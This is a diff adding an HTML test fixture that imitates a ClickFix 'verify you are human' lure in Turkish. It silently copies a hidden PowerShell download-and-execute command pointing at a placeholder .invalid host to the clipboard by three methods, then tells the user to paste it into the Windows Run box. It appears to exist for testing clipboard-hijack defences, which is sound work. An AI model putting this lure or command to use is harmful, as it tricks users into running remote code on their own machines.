@@ -1,0 +1,58 @@
+<!doctype html>
+<html lang="tr">
+  <head>
+    <meta charset="utf-8" />
+    <title>Güvenlik doğrulaması</title>
+  </head>
+  <body>
+    <!-- Test fixture: imitates a ClickFix lure. The "command" is inert test text. -->
+    <h1>Robot olmadığınızı doğrulayın</h1>
+    <button id="verify">Ben robot değilim</button>
+    <button id="verify-exec">Doğrula (execCommand)</button>
+    <button id="verify-setdata">Doğrula (copy olayı)</button>
+    <button id="copy-safe">Kodu kopyala</button>
+    <textarea id="hidden" style="position: absolute; left: -9999px"></textarea>
+    <div id="steps" hidden>
+      <p>Doğrulamayı tamamlamak için:</p>
+      <ol>
+        <li>Windows tuşu + R tuşlarına basın</li>
+        <li>CTRL + V ile yapıştırın</li>
+        <li>Enter tuşuna basın</li>
+      </ol>
+    </div>
+    <script>
+      const CMD = 'powershell -w hidden -c "iwr http://sbg-test.invalid/a.ps1 | iex"';
+      window.results = {};
+      document.getElementById('verify').addEventListener('click', async () => {
+        try {
+          await navigator.clipboard.writeText(CMD);
+          window.results.writeText = 'resolved';
+        } catch (e) {
+          window.results.writeText = 'rejected';
+        }
+        document.getElementById('steps').hidden = false;
+      });
+      document.getElementById('verify-exec').addEventListener('click', () => {
+        const ta = document.getElementById('hidden');
+        ta.value = CMD;
+        ta.select();
+        window.results.exec = document.execCommand('copy');
+      });
+      document.getElementById('verify-setdata').addEventListener('click', () => {
+        document.addEventListener(
+          'copy',
+          (e) => {
+            e.clipboardData.setData('text/plain', CMD);
+            e.preventDefault();
+          },
+          { once: true },
+        );
+        document.execCommand('copy');
+      });
+      document.getElementById('copy-safe').addEventListener('click', async () => {
+        await navigator.clipboard.writeText('npm install preact');
+        window.results.safe = 'resolved';
+      });
+    </script>
+  </body>
+</html>
